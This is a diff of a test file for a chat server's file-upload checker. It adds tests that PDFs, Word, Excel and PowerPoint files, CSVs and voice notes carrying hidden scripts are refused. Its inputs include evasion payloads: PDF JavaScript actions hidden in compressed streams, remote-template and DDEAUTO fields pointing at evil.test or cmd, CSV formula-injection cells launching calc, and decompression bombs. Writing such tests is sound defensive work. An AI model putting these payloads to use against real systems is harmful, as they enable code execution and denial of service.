@@ -1,4 +1,5 @@
 /** Slice 14.4a: what a chat file may be, by its own bytes, and how it is named (docs/PHASE_14.md). */
+import { readFileSync } from "node:fs";
 import { deflateSync } from "node:zlib";
 
 import { describe, expect, it } from "vitest";
@@ -13,7 +14,9 @@ import {
 import { packStoredZip } from "@/server/people/import/zip-guard";
 import { zipFiles } from "@/server/reports/zip";
 import { checkChatFile, checkSmallPhoto } from "@/server/chat/file-check";
+import { checkInThread } from "@/server/chat/file-check-thread";
 
+import { checkerModule, OUT } from "../../scripts/build-chat-checker.mjs";
 import { jpeg, png, sound, webp } from "./fixtures/chat-files";
 
 const bytes = (text: string) => new Uint8Array(Buffer.from(text, "latin1"));
@@ -155,7 +158,7 @@ describe("PDF", () => {
       ok(
         "document",
         "pdf",
-        pdf("1 0 obj <</Length 14>>\nstream\nx /JavaScript y\nendstream endobj"),
+        pdf("1 0 obj <</Length 14>>\nstream\nx /JS y /Launched\nendstream endobj"),
       ),
     ).toBe(true);
     expect(ok("document", "pdf", packed("1 0 <</Type /Catalog>>"))).toBe(true);
@@ -191,13 +194,18 @@ const MAIN = {
   xlsx: "application/vnd.openxmlformats-officedocument.spreadsheetml.sheet.main+xml",
   pptx: "application/vnd.openxmlformats-officedocument.presentationml.presentation.main+xml",
 };
+const MAIN_PART = {
+  docx: "word/document.xml",
+  xlsx: "xl/workbook.xml",
+  pptx: "ppt/presentation.xml",
+};
 function office(
   ext: keyof typeof MAIN,
   parts: Record<string, string | Uint8Array> = {},
   type: string = MAIN[ext],
 ) {
   const all = {
-    "[Content_Types].xml": `<Types><Override PartName="/main.xml" ContentType="${type}"/></Types>`,
+    "[Content_Types].xml": `<Types><Override PartName="/${MAIN_PART[ext]}" ContentType="${type}"/></Types>`,
     ...parts,
   };
   return packStoredZip(
@@ -213,7 +221,10 @@ function office(
 function deflatedOffice(size: number): Uint8Array {
   const packed = zipFiles(
     [
-      { name: "zContent_Typesz.xml", content: `<Override ContentType="${MAIN.xlsx}"/>` },
+      {
+        name: "zContent_Typesz.xml",
+        content: `<Types><Override PartName="/xl/workbook.xml" ContentType="${MAIN.xlsx}"/></Types>`,
+      },
       { name: "sheet.xml", content: new Uint8Array(size) },
     ],
     "2026-12-23",
@@ -319,7 +330,10 @@ describe("Word, Excel and PowerPoint", () => {
       "a simple field",
       { "word/header1.xml": '<w:fldSimple w:instr="INCLUDEPICTURE http://evil.test/a"/>' },
     ],
-  ])("refuses %s", (_, parts) => expect(ok("document", "docx", office("docx", parts))).toBe(false));
+  ])("refuses %s", (_, parts) => {
+    const answer = checkChatFile("document", "docx", office("docx", parts));
+    expect(answer).toMatchObject({ message: expect.stringContaining("holds a macro") });
+  });
 
   it("refuses data connections and DDE links in Excel", () => {
     expect(ok("document", "xlsx", office("xlsx", { "xl/connections.xml": "<connections/>" }))).toBe(
@@ -366,48 +380,322 @@ describe("Word, Excel and PowerPoint", () => {
   });
 });
 
+/** The reviewer's examples (security review of 770db82), each accepted before it. */
+describe("ways round the check", () => {
+  const flate = (text: string) => deflateSync(Buffer.from(text, "latin1")).toString("latin1");
+  const script = "<</S/JavaScript/JS(app.alert(1))>>";
+  const stream = (dict: string, data: string, word = "stream\n") =>
+    `5 0 obj <<${dict}>>\n${word}${data}\nendstream endobj`;
+  const objects = "/N 1 /First 4 /Filter/FlateDecode";
+
+  it.each<[string, string]>([
+    ["a comment that says stream", `%stream\n1 0 obj ${script} endobj\n%endstream`],
+    ["a script inside a picture's bytes", stream("/Length 9", `x 1 0 obj ${script} endobj`)],
+    [
+      "a space after the word stream",
+      stream(`/Type/ObjStm ${objects}`, flate(`1 0 ${script}`), "stream \n"),
+    ],
+    ["packed objects without their type", stream(objects, flate(`1 0 ${script}`))],
+    [
+      "a comment inside what is said",
+      stream(`/N 1 /First 4 %>>stream\n/Filter/FlateDecode`, flate(`1 0 ${script}`)),
+    ],
+    [
+      "the first object given elsewhere",
+      stream("/N 1 /First 9 0 R /Filter/FlateDecode", flate(`1 0 ${script}`)),
+    ],
+    ["a predictor", stream(`${objects} /DecodeParms<</Predictor 12>>`, flate("anything"))],
+    ["two filters", stream("/N 1 /First 4 /Filter[/ASCIIHexDecode/FlateDecode]", "00>")],
+    [
+      "one cut short after a false end",
+      stream(objects, `${flate(`1 0 ${"x".repeat(500)}${script}`).slice(0, 20)}\nendstream`),
+    ],
+    ["a short name among packed objects", stream(objects, flate("1 0 <</S/Any/JS(x)>>"))],
+    ["a form that sends itself", "1 0 obj <</S/Submit#46orm>> endobj"],
+    ["a sound that runs a script", "1 0 obj <</S/Rendition/JS(x)>> endobj"],
+  ])("PDF: %s", (_, body) => expect(ok("document", "pdf", pdf(body))).toBe(false));
+
+  it("PDF: an outline before a colour profile is no reason to refuse", () => {
+    const body = `1 0 obj <</Type/Outlines /First 5 0 R /Last 6 0 R>> endobj\n${stream("/N 3 /Filter/FlateDecode", flate("a colour profile"))}\n${stream("/Filter/DCTDecode /DecodeParms<</ColorTransform 0>>", "\u00ff\u00d8 picture")}`;
+    expect(ok("document", "pdf", pdf(body))).toBe(true);
+  });
+
+  const outside = (name: string) =>
+    `<${name}s><${name} Id="a" Type="http://x/attachedTemplate" Target="https://evil.test/a.dotm" TargetMode="External"/></${name}s>`;
+  it.each<[string, Record<string, string | Uint8Array>]>([
+    [
+      "a prefix of 41 letters",
+      { "word/_rels/settings.xml.rels": outside(`${"p".repeat(41)}:Relationship`) },
+    ],
+    ["a prefix in other letters", { "word/_rels/settings.xml.rels": outside("ọ̀rọ̀:Relationship") }],
+    [
+      "a field in a part elsewhere",
+      { "extra/story.xml": "<w:instrText>DDEAUTO c:\\cmd</w:instrText>" },
+    ],
+    ["a field in deeper folders", { "word/a/b/c.xml": "<ọ:instrText>DDE x</ọ:instrText>" }],
+    [
+      "a file inside that isn't where it says",
+      { "word/_rels/document.xml.rels": rel("package", "media/tool.dat", "") },
+    ],
+    [
+      "another way of writing letters",
+      { "word/header1.xml": '<?xml version="1.0" encoding="UTF-7"?><a/>' },
+    ],
+  ])("Word: %s", (_, parts) => {
+    expect(checkChatFile("document", "docx", office("docx", parts))).toMatchObject({
+      message: expect.stringContaining("holds a macro"),
+    });
+  });
+
+  it("Word: the main part somewhere else, or twice", () => {
+    const types = (...parts: string[]) => ({
+      "[Content_Types].xml": `<Types>${parts.map((p) => `<Override PartName="${p}" ContentType="${MAIN.docx}"/>`).join("")}</Types>`,
+    });
+    expect(ok("document", "docx", office("docx", types("/word/document.xml")))).toBe(true);
+    expect(ok("document", "docx", office("docx", types("/other/document.xml")))).toBe(false);
+    expect(
+      ok("document", "docx", office("docx", types("/word/document.xml", "/word/two.xml"))),
+    ).toBe(false);
+  });
+
+  it("Excel: a link to another workbook only where it is read", () => {
+    const links = (target: string) =>
+      office("xlsx", { "xl/_rels/workbook.xml.rels": rel("externalLink", target, "") });
+    expect(ok("document", "xlsx", links("externalLinks/externalLink1.xml"))).toBe(true);
+    expect(ok("document", "xlsx", links("/hidden/link.xml"))).toBe(false);
+  });
+
+  it("PowerPoint: a chart's table is one that was checked", () => {
+    const parts = {
+      "ppt/charts/_rels/chart1.xml.rels": rel("package", "../embeddings/Sheet1.xlsx", ""),
+      "ppt/embeddings/Sheet1.xlsx": office("xlsx"),
+    };
+    expect(ok("document", "pptx", office("pptx", parts))).toBe(true);
+  });
+
+  it("CSV: a cell that starts a program", () => {
+    for (const cell of [
+      "=cmd|'/c calc'!A0",
+      "\"=cmd|' /c a,b'!A0\"",
+      " @SUM(1)|x!y",
+      "-cmd|'/c calc'!A1",
+      "+cmd|' /c calc'!A1",
+    ]) {
+      expect(ok("document", "csv", bytes(`Name,Site\nAda,${cell}\n`)), cell).toBe(false);
+      expect(ok("document", "csv", bytes(`${cell}\n`)), cell).toBe(false);
+    }
+    for (const line of ["a|b|c!", "=SUM(A1:A3),b", "-5|x!", "+2348012345678|Ada!", "=A1\nb|c!"]) {
+      expect(ok("document", "csv", bytes(`${line}\n`)), line).toBe(true);
+    }
+  });
+});
+
+describe("a voice note and nothing beside it", () => {
+  const box = (type: string, body: string) => {
+    const b = Buffer.alloc(8 + body.length);
+    b.writeUInt32BE(b.length, 0);
+    b.write(type + body, 4, "latin1");
+    return b;
+  };
+  const words = (checked: ReturnType<typeof checkChatFile>) =>
+    checked.ok ? Buffer.from(checked.bytes).toString("latin1") : "refused";
+
+  it("MP4: what a recorder may add is blanked, and nothing moves", () => {
+    for (const type of ["free", "skip", "udta", "uuid", "meta"]) {
+      const with_ = new Uint8Array(Buffer.concat([sound.m4a, box(type, "+06.5244+003.3792/")]));
+      const checked = checkChatFile("voice", "m4a", with_);
+      expect(words(checked), type).not.toContain("+06.5244");
+      expect(checked.ok && checked.bytes.length, type).toBe(with_.length);
+    }
+  });
+
+  it("MP4: anything else is refused", () => {
+    for (const type of ["emsg", "abcd", "moov"]) {
+      expect(
+        ok("voice", "m4a", new Uint8Array(Buffer.concat([sound.m4a, box(type, "x")]))),
+        type,
+      ).toBe(false);
+    }
+  });
+
+  it("WebM: tags and titles are blanked, attachments and what follows are refused", () => {
+    const b = Buffer.from(sound.webm);
+    // The segment made one of unknown length, as a browser records it, so parts can be added.
+    const at = b.indexOf(Buffer.from([0x18, 0x53, 0x80, 0x67])) + 4;
+    b.fill(0xff, at, at + 8);
+    b[at] = 0x01;
+    const tags = Buffer.concat([
+      Buffer.from([0x12, 0x54, 0xc3, 0x67, 0x92]),
+      Buffer.from("+06.5244+003.3792/"),
+    ]);
+    const tagged = checkChatFile("voice", "webm", new Uint8Array(Buffer.concat([b, tags])));
+    expect(tagged.ok).toBe(true);
+    expect(words(tagged)).not.toMatch(/\+06|Lavf/);
+    const attached = Buffer.concat([b, Buffer.from([0x19, 0x41, 0xa4, 0x69, 0x81, 0x00])]);
+    expect(ok("voice", "webm", new Uint8Array(attached))).toBe(false);
+    expect(ok("voice", "webm", new Uint8Array(Buffer.concat([b, Buffer.from("<script>")])))).toBe(
+      false,
+    );
+    expect(
+      ok("voice", "webm", new Uint8Array(Buffer.concat([Buffer.from(sound.webm), tags]))),
+    ).toBe(false);
+  });
+});
+
+/** At the full limits, in the thread the server uses: quickly, in little memory, and never accepted. */
 describe("files made to keep the server busy", () => {
-  const quick = (work: () => void) => {
-    const begun = performance.now();
-    work();
-    expect(performance.now() - begun).toBeLessThan(3_000);
+  const MB = 1024 * 1024;
+  const fill = (piece: string, size: number) =>
+    Buffer.from(piece.repeat(Math.ceil(size / piece.length)).slice(0, size), "latin1");
+  const packedOffice = (parts: [string, Buffer][]) => {
+    // Our own zips never hold a folder or a bracket: the names are put in afterwards.
+    const names = parts.map(([name], i) => ({ name, stand: `z${i}`.padEnd(name.length, "z") }));
+    const zip = zipFiles(
+      [
+        {
+          name: "zContent_Typesz.xml",
+          content: `<Types><Override PartName="/word/document.xml" ContentType="${MAIN.docx}"/></Types>`,
+        },
+        ...parts.map(([, content], i) => ({ name: names[i]!.stand, content })),
+      ],
+      "2026-12-23",
+    );
+    const b = Buffer.from(zip);
+    for (const { name, stand } of [
+      ...names,
+      { name: "[Content_Types].xml", stand: "zContent_Typesz.xml" },
+    ]) {
+      for (let at = b.indexOf(stand); at >= 0; at = b.indexOf(stand, at + 1))
+        b.write(name, at, "latin1");
+    }
+    return new Uint8Array(b);
+  };
+  const packedPdf = (unpacked: Buffer) => {
+    const data = deflateSync(unpacked).toString("latin1");
+    return pdf(
+      `5 0 obj <</Type/ObjStm /N 1 /First 4 /Filter/FlateDecode>>\nstream\n${data}\nendstream endobj`,
+    );
   };
 
-  it("are answered quickly", () => {
-    const many = (piece: string) => piece.repeat(Math.ceil(3_000_000 / piece.length));
-    quick(() =>
-      ok("document", "docx", office("docx", { "word/_rels/a.xml.rels": many("<Relationship ") })),
-    );
-    quick(() =>
-      ok(
-        "document",
-        "docx",
-        office("docx", { "word/_rels/a.xml.rels": many('<Relationship a="') }),
-      ),
-    );
-    quick(() =>
-      ok("document", "docx", office("docx", { "word/document.xml": many("<w:instrText ") })),
-    );
-    quick(() =>
-      ok(
-        "document",
-        "docx",
-        office("docx", { "word/document.xml": `<w:instrText>${many('HYPERLINK "')}` }),
-      ),
-    );
-    quick(() => ok("document", "pdf", pdf(many("1 0 obj <</A /B>> stream "))));
-    quick(() => ok("document", "pdf", pdf(many("/A"))));
-    quick(() => ok("photo", "jpg", new Uint8Array(3_000_000).fill(0xff)));
+  const cases: [string, "pdf" | "docx" | "csv" | "webm", () => Uint8Array][] = [
+    ["a PDF of nothing but names", "pdf", () => packedPdf(fill("/a", 59 * MB))],
+    ["one just under what may be unpacked", "pdf", () => packedPdf(fill("/a ", 19.9 * MB))],
+    ["one in the open", "pdf", () => pdf(fill("/N/First ", 9.9 * MB).toString("latin1"))],
+    ["one of nothing but streams", "pdf", () => pdf(fill("stream\n", 9.9 * MB).toString("latin1"))],
+    [
+      "one of comments that say stream",
+      "pdf",
+      () => pdf(fill("%>>stream\n", 9.9 * MB).toString("latin1")),
+    ],
+    [
+      "Word with three great lists of links",
+      "docx",
+      () =>
+        packedOffice(
+          ["a", "b", "c"].map((n) => [
+            `word/_rels/${n}.xml.rels`,
+            fill('<Relationship a="b"/>', 59 * MB),
+          ]),
+        ),
+    ],
+    [
+      "tags that never end",
+      "docx",
+      () => packedOffice([["word/a.xml", fill("<instrText ", 9.9 * MB)]]),
+    ],
+    [
+      "a tag of attributes",
+      "docx",
+      () =>
+        packedOffice([
+          ["word/a.xml", Buffer.concat([Buffer.from("<fldSimple "), fill('a="b" ', 9.9 * MB)])],
+        ]),
+    ],
+    [
+      "one endless word in a tag",
+      "docx",
+      () =>
+        packedOffice([
+          ["word/a.xml", Buffer.concat([Buffer.from("<fldSimple "), fill("a", 9.9 * MB)])],
+        ]),
+    ],
+    [
+      "quotes that never close",
+      "docx",
+      () => packedOffice([["word/a.xml", fill("<fldSimple a='", 9.9 * MB)]]),
+    ],
+    [
+      "one that unpacks to 1 GB",
+      "docx",
+      () =>
+        packedOffice(
+          Array.from(
+            { length: 5 },
+            (_, i) => [`word/media/${i}.png`, Buffer.alloc(200 * MB)] as [string, Buffer],
+          ),
+        ),
+    ],
+    ["a sheet of bars", "csv", () => new Uint8Array(fill("=|", 9.9 * MB))],
+  ];
+  const harmless = new Set([
+    "one just under what may be unpacked",
+    "one in the open",
+    "a sheet of bars",
+  ]);
+  it.each(cases)("%s", { timeout: 60_000 }, async (name, ext, make) => {
+    const file = make();
+    const peak = process.resourceUsage().maxRSS;
+    const begun = performance.now();
+    const answer = await checkInThread("document", ext, file);
+    expect(performance.now() - begun).toBeLessThan(3_000);
+    // In KB. The file itself, one copy of it, what is unpacked, and the thread.
+    expect((process.resourceUsage().maxRSS - peak) / 1024).toBeLessThan(350);
+    // Plain names, however many, and a sheet of bars hold nothing that runs: only the work is limited.
+    expect(answer?.checked.ok).toBe(harmless.has(name));
   });
 
   it("files inside share one limit for what they unpack to", () => {
-    const zeros = deflatedOffice(60 * 1024 * 1024);
-    const parts = Object.fromEntries(
-      Array.from({ length: 8 }, (_, i) => [`word/embeddings/a${i}.xlsx`, zeros]),
-    );
-    expect(checkChatFile("document", "docx", office("docx", parts)).ok).toBe(false);
-    expect(ok("document", "docx", office("docx", { "word/embeddings/a.xlsx": zeros }))).toBe(true);
+    const zeros = deflatedOffice(30 * MB);
+    const parts = (n: number) =>
+      Object.fromEntries(
+        Array.from({ length: n }, (_, i) => [`word/embeddings/a${i}.xlsx`, zeros]),
+      );
+    expect(ok("document", "docx", office("docx", parts(2)))).toBe(true);
+    expect(checkChatFile("document", "docx", office("docx", parts(4)))).toMatchObject({
+      message: expect.stringContaining("unpacks"),
+    });
   }, 20_000);
+});
+
+describe("the thread", () => {
+  it("answers as the check does, the small photo with it", async () => {
+    const photo = await checkInThread("photo", "jpg", jpeg, webp);
+    expect(photo?.checked).toMatchObject({ ok: true, width: 32, height: 24 });
+    expect(photo?.small?.ext).toBe("webp");
+    const page = await checkInThread("document", "txt", bytes("<html>"));
+    expect(page?.checked).toEqual(checkChatFile("document", "txt", bytes("<html>")));
+  });
+
+  it("stopped for taking too long means refused", async () => {
+    const answer = await checkInThread("photo", "jpg", jpeg, null, 0);
+    expect(answer?.checked).toMatchObject({
+      ok: false,
+      message: expect.stringContaining("too complicated"),
+    });
+  });
+
+  it("two at once, a few wait, and more are asked to try again", async () => {
+    const all = await Promise.all(
+      Array.from({ length: 12 }, () => checkInThread("photo", "jpg", jpeg)),
+    );
+    expect(all.filter((a) => a === null)).toHaveLength(2);
+    expect(all.filter((a) => a?.checked.ok)).toHaveLength(10);
+    expect((await checkInThread("photo", "jpg", jpeg))?.checked.ok).toBe(true);
+  });
+
+  it("runs the check as it is written now: node scripts/build-chat-checker.mjs", () => {
+    expect(readFileSync(OUT, "utf8")).toBe(checkerModule());
+  });
 });
 
 describe("CSV and text", () => {
